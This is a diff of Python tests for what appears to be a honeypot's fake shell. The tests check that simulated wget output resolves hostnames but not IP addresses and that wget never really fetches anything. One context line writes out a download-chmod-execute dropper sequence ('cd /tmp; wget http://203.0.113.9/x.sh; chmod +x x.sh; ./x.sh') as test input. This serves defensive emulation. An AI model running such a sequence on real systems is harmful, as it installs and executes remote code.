@@ -52,6 +52,16 @@ def test_busybox_detection_probe():
     assert out == "BEEFLAG: applet not found\n" and status == 127
 
 
+def test_wget_resolves_names_but_not_addresses():
+    shell = FakeShell("srv", "root")
+    out = run(shell, "wget http://203.0.113.9:8080/x.sh 2>&1")
+    assert "Resolving" not in out
+    assert "\nConnecting to 203.0.113.9:8080... connected.\n" in out
+    out = run(shell, "wget https://files.example/x.sh 2>&1")
+    assert "\nResolving files.example (files.example)... " in out
+    assert "|:443... connected.\n" in out
+
+
 def test_wget_leaves_a_file_and_never_fetches():
     shell = FakeShell()
     out = run(shell, "cd /tmp; wget http://203.0.113.9/x.sh; chmod +x x.sh; ./x.sh")
